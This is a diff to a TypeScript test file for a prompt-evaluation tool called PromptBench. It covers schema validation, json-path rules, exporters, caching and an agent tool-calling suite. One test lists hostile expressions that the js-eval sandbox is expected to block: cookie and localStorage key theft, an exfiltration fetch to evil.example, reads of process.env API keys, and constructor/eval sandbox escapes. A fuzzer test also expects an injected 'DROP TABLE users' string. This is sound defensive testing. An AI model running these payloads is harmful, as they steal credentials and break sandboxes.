@@ -10,9 +10,22 @@ import {
 } from './assertions';
 import { parseCsvToTestCases, parseSimpleYaml, parseSuiteText, toYaml } from './codecs';
 import { computeDiff, diffStats } from './diff';
-import { generateJUnitXmlReport, generateMarkdownReport } from './export';
+import {
+  generateCsvReport,
+  generateJUnitXmlReport,
+  generateMarkdownReport,
+  generateSarifReport,
+} from './export';
+import { generateAdversarialTestCases } from './fuzzer';
 import { generatePromptOptimization } from './optimizer';
+import {
+  clearProviderCache,
+  getProviderCacheSize,
+  invokeProvider,
+  testProviderConnection,
+} from './providers';
 import { computeRegressionMap, runEvalSuite } from './runner';
+import { decodeSuiteFromHash, encodeSuiteToHash } from './share';
 import { extractTemplateVariables, lintPromptVariant, renderTemplate } from './template';
 import { estimateCostUsd, estimateTokens, formatUsd } from './tokens';
 import { DEFAULT_PROVIDERS, PRESET_SUITES } from '../data/presets';
@@ -49,9 +62,24 @@ describe('Template engine & Prompt Linter', () => {
   });
 });
 
-describe('13-Rule Assertions Engine', () => {
-  it('parses raw JSON and fenced markdown JSON blocks', () => {
+describe('13-Rule Assertions Engine & v3.0 Recursive Contracts', () => {
+  it('parses raw JSON objects, root JSON arrays, and fenced markdown JSON blocks', () => {
     expect(extractJson('{"a": 1}').ok).toBe(true);
+
+    const arr = extractJson('[{"tool": "search_docs"}, {"tool": "query_metrics"}]');
+    expect(arr.ok).toBe(true);
+    if (arr.ok) {
+      expect(arr.strippedFence).toBe(false);
+      expect(Array.isArray(arr.value)).toBe(true);
+    }
+
+    const proseArr = extractJson('Here are the items:\n[{"id": 1}, {"id": 2}]\nDone.');
+    expect(proseArr.ok).toBe(true);
+    if (proseArr.ok) {
+      expect(proseArr.strippedFence).toBe(true);
+      expect(proseArr.value).toEqual([{ id: 1 }, { id: 2 }]);
+    }
+
     const fenced = extractJson('Sure:\n```json\n{"a": 2}\n```');
     expect(fenced.ok).toBe(true);
     if (fenced.ok) {
@@ -60,7 +88,7 @@ describe('13-Rule Assertions Engine', () => {
     }
   });
 
-  it('validates JSON Schema required keys, types, enums, and numeric ranges', () => {
+  it('validates top-level JSON Schema required keys, types, enums, and numeric ranges', () => {
     const schema = {
       required: ['category', 'confidence'],
       properties: {
@@ -72,20 +100,109 @@ describe('13-Rule Assertions Engine', () => {
     expect(validateJsonSchema({ category: 'other', confidence: 1.5 }, schema).valid).toBe(false);
   });
 
-  it('evaluates json-path expressions with comparisons & nested keys', () => {
-    const data = { category: 'billing', confidence: 0.91, meta: { safe: true }, items: [1, 2, 3] };
+  it('validates recursive nested objects, arrays, minItems/maxItems, minLength/maxLength & pattern', () => {
+    const nestedSchema = {
+      required: ['action', 'calls'],
+      properties: {
+        action: { type: 'string' as const, minLength: 4, maxLength: 20, pattern: '^[a-z_]+$' },
+        calls: {
+          type: 'array' as const,
+          minItems: 1,
+          maxItems: 3,
+          items: {
+            type: 'object' as const,
+            required: ['tool', 'args'],
+            properties: {
+              tool: { type: 'string' as const, enum: ['query_metrics', 'search_docs'] },
+              args: {
+                type: 'object' as const,
+                required: ['service'],
+                properties: {
+                  service: { type: 'string' as const, minLength: 2 },
+                },
+              },
+            },
+          },
+        },
+      },
+    };
+
+    const goodPayload = {
+      action: 'call_tool',
+      calls: [{ tool: 'query_metrics', args: { service: 'checkout-api' } }],
+    };
+    expect(validateJsonSchema(goodPayload, nestedSchema).valid).toBe(true);
+
+    const badEmptyArray = { action: 'call_tool', calls: [] };
+    const badRes1 = validateJsonSchema(badEmptyArray, nestedSchema);
+    expect(badRes1.valid).toBe(false);
+    expect(badRes1.errors.some((e) => e.includes('minItems'))).toBe(true);
+
+    const badNestedItem = {
+      action: 'INVALID-UPPER',
+      calls: [{ tool: 'delete_account', args: { service: 'x' } }],
+    };
+    const badRes2 = validateJsonSchema(badNestedItem, nestedSchema);
+    expect(badRes2.valid).toBe(false);
+    expect(badRes2.errors.some((e) => e.includes('pattern'))).toBe(true);
+    expect(badRes2.errors.some((e) => e.includes('calls[0].tool'))).toBe(true);
+    expect(badRes2.errors.some((e) => e.includes('calls[0].args.service'))).toBe(true);
+  });
+
+  it('evaluates json-path expressions with bracket array indices, negative indices & string operators', () => {
+    const data = {
+      category: 'billing',
+      confidence: 0.91,
+      summary: 'Urgent duplicate charge on invoice INV-42',
+      meta: { safe: true },
+      items: [
+        { id: 'first', price: 19.5 },
+        { id: 'last', price: 450 },
+      ],
+    };
     expect(evaluateJsonPathRule(data, 'category == "billing"').passed).toBe(true);
     expect(evaluateJsonPathRule(data, 'confidence >= 0.85').passed).toBe(true);
     expect(evaluateJsonPathRule(data, 'meta.safe == true').passed).toBe(true);
-    expect(evaluateJsonPathRule(data, 'items.length > 2').passed).toBe(true);
-    expect(evaluateJsonPathRule(data, 'confidence < 0.5').passed).toBe(false);
+    expect(evaluateJsonPathRule(data, 'items.length == 2').passed).toBe(true);
+    expect(evaluateJsonPathRule(data, 'items[0].id == "first"').passed).toBe(true);
+    expect(evaluateJsonPathRule(data, 'items[-1].price >= 400').passed).toBe(true);
+    expect(evaluateJsonPathRule(data, 'summary startsWith "Urgent"').passed).toBe(true);
+    expect(evaluateJsonPathRule(data, 'summary endsWith "INV-42"').passed).toBe(true);
+    expect(evaluateJsonPathRule(data, 'summary matches "INV-\\d+"').passed).toBe(true);
+    expect(evaluateJsonPathRule(data, 'items[9].id == "missing"').passed).toBe(false);
   });
 
   it('evaluates js-eval boolean and numeric scoring expressions safely', () => {
     const out = '{"priority":"high","confidence":0.95}';
-    expect(evaluateJsExpression('json && json.priority === "high"', out, { latencyMs: 100, estimatedCostUsd: 0 }).passed).toBe(true);
-    expect(evaluateJsExpression('0.88', out, { latencyMs: 100, estimatedCostUsd: 0 }).score).toBe(88);
-    expect(evaluateJsExpression('nonexistent.prop.boom', out, { latencyMs: 100, estimatedCostUsd: 0 }).passed).toBe(false);
+    const metrics = { latencyMs: 100, estimatedCostUsd: 0 };
+    expect(evaluateJsExpression('json && json.priority === "high"', out, metrics).passed).toBe(true);
+    expect(evaluateJsExpression('0.88', out, metrics).score).toBe(88);
+    expect(evaluateJsExpression('Object.isFrozen(json)', out, metrics).passed).toBe(true);
+    expect(evaluateJsExpression('nonexistent.prop.boom', out, metrics).passed).toBe(false);
+  });
+
+  it('blocks dangerous browser, Node, network, and prototype-escape identifiers in js-eval sandbox', () => {
+    const out = '{"ok":true}';
+    const metrics = { latencyMs: 50, estimatedCostUsd: 0 };
+    const maliciousPayloads = [
+      'localStorage.getItem("promptbench.v2.providers")',
+      'window.location.href',
+      'document.cookie',
+      'fetch("https://evil.example/exfil")',
+      'globalThis.alert(1)',
+      'process.env.OPENAI_API_KEY',
+      'json.constructor.constructor("return 1")()',
+      'json.__proto__',
+      'Function("return 1")()',
+      'eval("1+1")',
+    ];
+
+    for (const expr of maliciousPayloads) {
+      const res = evaluateJsExpression(expr, out, metrics);
+      expect(res.passed).toBe(false);
+      expect(res.score).toBe(0);
+      expect(res.message).toContain('Blocked unsafe identifier');
+    }
   });
 
   it('evaluates llm-rubric heuristic judge for citations and hallucination refusal', () => {
@@ -127,7 +244,7 @@ describe('13-Rule Assertions Engine', () => {
   });
 });
 
-describe('YAML & CSV Codecs', () => {
+describe('YAML, CSV & Shareable Permalink Codecs', () => {
   it('round-trips a full EvalSuite through YAML serialization and parsing', () => {
     const original = PRESET_SUITES[1];
     const yaml = toYaml(original);
@@ -155,14 +272,54 @@ describe('YAML & CSV Codecs', () => {
     expect(cases[0].variables.ticket).toBe('Charged twice, please help!');
     expect(cases[0].assertions[0].value).toBe('billing');
   });
+
+  it('compresses and decodes an EvalSuite via zero-backend #pb= URL hash permalink', async () => {
+    const original = PRESET_SUITES[2]; // Agent Tool-Calling suite
+    const hash = await encodeSuiteToHash(original);
+    expect(hash.startsWith('#pb=')).toBe(true);
+
+    const decoded = await decodeSuiteFromHash(hash);
+    expect(decoded).not.toBeNull();
+    expect(decoded!.id).toBe(original.id);
+    expect(decoded!.name).toBe(original.name);
+    expect(decoded!.variants.length).toBe(original.variants.length);
+    expect(decoded!.testCases.length).toBe(original.testCases.length);
+    expect(await decodeSuiteFromHash('#invalid-hash')).toBeNull();
+  });
 });
 
-describe('LCS Diff & Token / Cost Estimator', () => {
-  it('detects word-level additions and removals cleanly', () => {
+describe('Red-Team Fuzz Generator, Fast LCS Diff & Token Estimator', () => {
+  it('generates localized adversarial Red-Team & Unicode boundary test cases', () => {
+    const suite = PRESET_SUITES[0];
+    const enCases = generateAdversarialTestCases(suite, 'en');
+    expect(enCases.length).toBe(3);
+    expect(enCases[0].tags).toContain('red-team');
+    expect(enCases[0].variables.ticket).toContain('DROP TABLE users');
+    expect(enCases[1].assertions.some((a) => a.type === 'not-contains' && a.value === '```')).toBe(true);
+
+    const zhCases = generateAdversarialTestCases(suite, 'zh');
+    expect(zhCases[0].name).toContain('[红队]');
+  });
+
+  it('trims shared prefix/suffix and computes exact word & line diffs accurately', () => {
     const segs = computeDiff('Return JSON output', 'Return strict raw JSON output only', 'word');
     const stats = diffStats(segs);
     expect(stats.added).toBeGreaterThan(0);
     expect(stats.unchanged).toBeGreaterThan(0);
+    const reconstructed = segs
+      .filter((s) => s.type !== 'remove')
+      .map((s) => s.text)
+      .join('');
+    expect(reconstructed).toBe('Return strict raw JSON output only');
+
+    // Identical strings fast-path
+    const same = computeDiff('exact match', 'exact match', 'word');
+    expect(same).toEqual([{ type: 'equal', text: 'exact match' }]);
+
+    // Line-mode multiline diff with shared prefix/suffix
+    const lineDiff = computeDiff('line1\nold2\nline3', 'line1\nnew2\nline3', 'line');
+    expect(lineDiff.some((s) => s.type === 'remove' && s.text.includes('old2'))).toBe(true);
+    expect(lineDiff.some((s) => s.type === 'add' && s.text.includes('new2'))).toBe(true);
   });
 
   it('estimates CJK & Latin tokens and model costs accurately', () => {
@@ -173,7 +330,54 @@ describe('LCS Diff & Token / Cost Estimator', () => {
   });
 });
 
-describe('Multi-Model Runner, Repeat Trials, Regression & Auto-Optimizer', () => {
+describe('Provider Cache, Connection Ping, Agent Suite, Runner & Exporters', () => {
+  it('supports deterministic temp=0 response caching and provider connection ping', async () => {
+    clearProviderCache();
+    expect(getProviderCacheSize()).toBe(0);
+
+    const cachedProvider = { ...DEFAULT_PROVIDERS[0], temperature: 0, useCache: true };
+    const first = await invokeProvider({
+      provider: cachedProvider,
+      systemPrompt: 'Return valid JSON only: {"ok": true}',
+      userPrompt: 'Customer_Ticket: Double billed',
+      temperature: 0,
+      trialSeed: 0,
+    });
+    expect(first.cached).toBe(false);
+    expect(getProviderCacheSize()).toBe(1);
+
+    const second = await invokeProvider({
+      provider: cachedProvider,
+      systemPrompt: 'Return valid JSON only: {"ok": true}',
+      userPrompt: 'Customer_Ticket: Double billed',
+      temperature: 0,
+      trialSeed: 0,
+    });
+    expect(second.cached).toBe(true);
+    expect(second.output).toBe(first.output);
+
+    const ping = await testProviderConnection(DEFAULT_PROVIDERS[0]);
+    expect(ping.ok).toBe(true);
+    expect(ping.preview.length).toBeGreaterThan(0);
+    clearProviderCache();
+  });
+
+  it('evaluates the 6th preset suite (Agent Tool-Calling & Permission Guardrails) accurately', async () => {
+    const agentSuite = PRESET_SUITES.find((s) => s.id === 'agent-tool-calling')!;
+    expect(agentSuite).toBeDefined();
+
+    const run = await runEvalSuite({
+      suite: agentSuite,
+      providers: [DEFAULT_PROVIDERS[0]],
+      concurrency: 4,
+    });
+
+    const unguarded = run.summaries.find((s) => s.variantId === 'ag-v1')!;
+    const guarded = run.summaries.find((s) => s.variantId === 'ag-v2-guarded')!;
+    expect(unguarded.passRate).toBe(0);
+    expect(guarded.passRate).toBe(100);
+  });
+
   it('runs multi-model arena with streaming callbacks and Pareto badges', async () => {
     const suite = PRESET_SUITES[0];
     const providers = [DEFAULT_PROVIDERS[0], DEFAULT_PROVIDERS[1]];
@@ -222,7 +426,7 @@ describe('Multi-Model Runner, Repeat Trials, Regression & Auto-Optimizer', () =>
     expect(map.c2.scoreDelta).toBe(-50);
   });
 
-  it('auto-optimizes a failing baseline prompt so it passes strict assertions', async () => {
+  it('auto-optimizes failing baseline prompts across both JSON Triage and Agent Tool suites', async () => {
     const suite = PRESET_SUITES[0];
     const provider = DEFAULT_PROVIDERS[0];
     const initialRun = await runEvalSuite({ suite, providers: [provider], concurrency: 4 });
@@ -237,7 +441,6 @@ describe('Multi-Model Runner, Repeat Trials, Regression & Auto-Optimizer', () =>
     expect(suggestion.rationale.length).toBeGreaterThan(0);
     expect(suggestion.systemPrompt.toLowerCase()).toContain('valid json only');
 
-    // Re-evaluating with the synthesized prompt should dramatically improve pass rate!
     const upgradedSuite = {
       ...suite,
       variants: [
@@ -250,9 +453,25 @@ describe('Multi-Model Runner, Repeat Trials, Regression & Auto-Optimizer', () =>
     };
     const reRun = await runEvalSuite({ suite: upgradedSuite, providers: [provider], concurrency: 4 });
     expect(reRun.summaries[0].passRate).toBe(100);
+
+    // Also verify auto-optimizer lifts Agent Tool-Calling ag-v1 from 0% -> 100%
+    const agentSuite = PRESET_SUITES.find((s) => s.id === 'agent-tool-calling')!;
+    const agentInit = await runEvalSuite({ suite: agentSuite, providers: [provider], concurrency: 4 });
+    const agentSuggestion = await generatePromptOptimization({
+      suite: agentSuite,
+      variant: agentSuite.variants[0],
+      results: agentInit.results,
+      provider,
+    });
+    const agentUpgraded = {
+      ...agentSuite,
+      variants: [{ ...agentSuite.variants[0], id: 'ag-auto', systemPrompt: agentSuggestion.systemPrompt }],
+    };
+    const agentReRun = await runEvalSuite({ suite: agentUpgraded, providers: [provider], concurrency: 4 });
+    expect(agentReRun.summaries[0].passRate).toBe(100);
   });
 
-  it('generates valid Markdown PR reports and JUnit XML reports', async () => {
+  it('generates valid Markdown, JUnit XML, RFC-4180 CSV, and GitHub SARIF 2.1.0 reports', async () => {
     const suite = PRESET_SUITES[1]; // RAG suite
     const run = await runEvalSuite({ suite, providers: [DEFAULT_PROVIDERS[0]], concurrency: 4 });
     const md = generateMarkdownReport(suite, run.summaries, run.results);
@@ -263,5 +482,19 @@ describe('Multi-Model Runner, Repeat Trials, Regression & Auto-Optimizer', () =>
     expect(xml).toContain('<?xml version="1.0"');
     expect(xml).toContain('<testsuites name="PromptBench"');
     expect(xml).toContain('<testcase ');
+
+    const csv = generateCsvReport(suite, run.results);
+    const csvLines = csv.trim().split('\n');
+    expect(csvLines[0]).toContain('suite_id,suite_name,test_case_id');
+    expect(csvLines.length).toBe(run.results.length + 1);
+
+    const sarifRaw = generateSarifReport(suite, run.results);
+    const sarif = JSON.parse(sarifRaw) as {
+      version: string;
+      runs: Array<{ tool: { driver: { name: string; version: string } }; results: unknown[] }>;
+    };
+    expect(sarif.version).toBe('2.1.0');
+    expect(sarif.runs[0].tool.driver.name).toBe('PromptBench');
+    expect(sarif.runs[0].results.length).toBeGreaterThan(0);
   });
 });
